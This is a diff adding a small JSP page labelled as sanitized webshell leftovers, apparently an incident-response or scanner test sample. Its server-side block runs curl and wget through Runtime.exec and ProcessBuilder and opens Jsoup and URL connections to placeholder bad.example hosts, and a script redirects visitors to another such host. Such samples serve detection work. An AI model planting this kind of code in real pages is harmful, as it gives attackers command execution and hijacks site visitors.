@@ -1,0 +1,15 @@
+<!DOCTYPE html>
+<html><head><title>Java Runtime / Jsoup IR sample</title></head>
+<body>
+<%-- sanitized webshell leftovers --%>
+<%
+Runtime.getRuntime().exec("curl https://java-runtime.bad.example/r");
+new ProcessBuilder("wget", "https://java-proc.bad.example/p").start();
+Jsoup.connect("https://java-jsoup.bad.example/j").get();
+URL u = new URL("https://java-url.bad.example/u");
+u.openStream();
+%>
+<script>
+top.location.href = "https://java-toploc.bad.example/t";
+</script>
+</body></html>
